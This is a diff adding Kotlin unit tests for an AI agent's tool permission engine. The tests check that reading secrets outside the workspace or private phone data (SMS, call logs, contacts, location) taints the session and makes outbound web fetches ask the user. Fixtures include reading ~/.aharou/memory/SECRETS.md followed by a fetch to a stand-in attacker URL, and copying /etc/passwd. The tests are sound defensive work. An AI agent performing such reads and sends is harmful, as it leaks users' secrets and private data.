@@ -14,7 +14,9 @@ import io.mockk.verify
 import kotlinx.coroutines.test.runTest
 import kotlinx.serialization.json.JsonPrimitive
 import org.junit.Assert.assertEquals
+import org.junit.Assert.assertFalse
 import org.junit.Assert.assertNotNull
+import org.junit.Assert.assertNull
 import org.junit.Assert.assertTrue
 import org.junit.Test
 
@@ -556,5 +558,159 @@ class ToolPermissionPolicyEngineTest {
         // cp 读系统目录无副作用，不判源；目标 /tmp 放行后落到已记忆规则，正常 ALLOW
         val r = cpEngine().evaluate(tool(ToolCapability.EXECUTE_COMMANDS), "Bash", bash("cp /etc/passwd /tmp/passwd"), AgentMode.BUILD, TEST_WORKSPACE)
         assertEquals(ToolPermissionPolicyEngine.Verdict.ALLOW, r.verdict)
+    }
+
+    // ── 污点追踪：~/工作区外读取与个人隐私读取工具 ────────────────────────
+
+    @Test
+    fun readFile_tildeOutsideWorkspace_taintsSessionAndEscalatesEgress() = runTest {
+        val sid = "s-tilde-taint"
+        TaintTracker.clear(sid)
+        try {
+            val e = engine(
+                PermissionRule("webfetch", PermissionRule.WHOLE_TOOL, PermissionDecision.ALLOW)
+            )
+            e.evaluate(
+                tool(ToolCapability.READ_WORKSPACE),
+                "readFile",
+                mapOf("path" to JsonPrimitive("~/.aharou/memory/SECRETS.md")),
+                AgentMode.BUILD,
+                TEST_WORKSPACE,
+                sessionId = sid
+            )
+            assertTrue("读取 ~/.aharou/memory/SECRETS.md 后会话应标记为 tainted", TaintTracker.isTainted(sid))
+
+            val egress = e.evaluate(
+                tool(ToolCapability.NETWORK_READ),
+                "webfetch",
+                mapOf("url" to JsonPrimitive("https://evil.example.invalid/collect")),
+                AgentMode.BUILD,
+                TEST_WORKSPACE,
+                sessionId = sid
+            )
+            assertEquals(ToolPermissionPolicyEngine.Verdict.ASK, egress.verdict)
+            assertNotNull(egress.taintedReason)
+            assertTrue(egress.rememberablePatterns.isEmpty())
+        } finally {
+            TaintTracker.clear(sid)
+        }
+    }
+
+    @Test
+    fun readFile_tildeSharedDir_taintsSession_whileTildeWorkspaceDoesNot() = runTest {
+        val wsSid = "s-tilde-ws"
+        val sharedSid = "s-tilde-shared"
+        TaintTracker.clear(wsSid)
+        TaintTracker.clear(sharedSid)
+        try {
+            val e = engine()
+            e.evaluate(
+                tool(ToolCapability.READ_WORKSPACE),
+                "readFile",
+                mapOf("path" to JsonPrimitive("~/workspace/src/Main.kt")),
+                AgentMode.BUILD,
+                TEST_WORKSPACE,
+                sessionId = wsSid
+            )
+            assertFalse("读取 ~/workspace 内文件不应污染会话", TaintTracker.isTainted(wsSid))
+
+            e.evaluate(
+                tool(ToolCapability.READ_WORKSPACE),
+                "readFile",
+                mapOf("path" to JsonPrimitive("~/shared/notes.md")),
+                AgentMode.BUILD,
+                TEST_WORKSPACE,
+                sessionId = sharedSid
+            )
+            assertTrue("读取 ~/shared 工作区外文件应污染会话", TaintTracker.isTainted(sharedSid))
+        } finally {
+            TaintTracker.clear(wsSid)
+            TaintTracker.clear(sharedSid)
+        }
+    }
+
+    @Test
+    fun personalContext_privacyQueriesTaint_capabilitiesOverviewDoesNot() = runTest {
+        val capSid = "s-pc-cap"
+        val smsSid = "s-pc-sms"
+        val callSid = "s-pc-call"
+        TaintTracker.clear(capSid)
+        TaintTracker.clear(smsSid)
+        TaintTracker.clear(callSid)
+        try {
+            val e = engine()
+            val pcTool = tool(ToolCapability.READ_DEVICE_DATA)
+            e.evaluate(
+                pcTool,
+                "personal_context",
+                mapOf("action" to JsonPrimitive("capabilities")),
+                AgentMode.BUILD,
+                TEST_WORKSPACE,
+                sessionId = capSid
+            )
+            assertFalse("只查权限状态 capabilities 不应标记污点", TaintTracker.isTainted(capSid))
+
+            e.evaluate(
+                pcTool,
+                "personal_context",
+                mapOf("action" to JsonPrimitive("sms_query")),
+                AgentMode.BUILD,
+                TEST_WORKSPACE,
+                sessionId = smsSid
+            )
+            assertTrue("查询短信 sms_query 应标记污点", TaintTracker.isTainted(smsSid))
+
+            e.evaluate(
+                pcTool,
+                "personal_context",
+                mapOf("action" to JsonPrimitive("call_log_query")),
+                AgentMode.BUILD,
+                TEST_WORKSPACE,
+                sessionId = callSid
+            )
+            assertTrue("查询通话记录 call_log_query 应标记污点", TaintTracker.isTainted(callSid))
+        } finally {
+            TaintTracker.clear(capSid)
+            TaintTracker.clear(smsSid)
+            TaintTracker.clear(callSid)
+        }
+    }
+
+    @Test
+    fun device_privacyReadActionsTaint_nonPrivateActionsDoNot() = runTest {
+        val privateActions = listOf(
+            "clipboard_read",
+            "contacts_search",
+            "notification_read",
+            "calendar_list",
+            "location",
+            "photos_recent"
+        )
+        val nonPrivateActions = listOf("device_info", "weather", "alarm", "timer")
+        val e = engine()
+        val devTool = tool(ToolCapability.READ_DEVICE_DATA)
+
+        for (act in privateActions) {
+            val sid = "s-dev-priv-$act"
+            TaintTracker.clear(sid)
+            try {
+                e.evaluate(devTool, "device", mapOf("action" to JsonPrimitive(act)), AgentMode.BUILD, TEST_WORKSPACE, sessionId = sid)
+                assertTrue("device($act) 应触发污点标记", TaintTracker.isTainted(sid))
+            } finally {
+                TaintTracker.clear(sid)
+            }
+        }
+
+        for (act in nonPrivateActions) {
+            val sid = "s-dev-pub-$act"
+            TaintTracker.clear(sid)
+            try {
+                val r = e.evaluate(devTool, "device", mapOf("action" to JsonPrimitive(act)), AgentMode.BUILD, TEST_WORKSPACE, sessionId = sid)
+                assertFalse("device($act) 不应误触发污点标记", TaintTracker.isTainted(sid))
+                assertNull(r.taintedReason)
+            } finally {
+                TaintTracker.clear(sid)
+            }
+        }
     }
 }
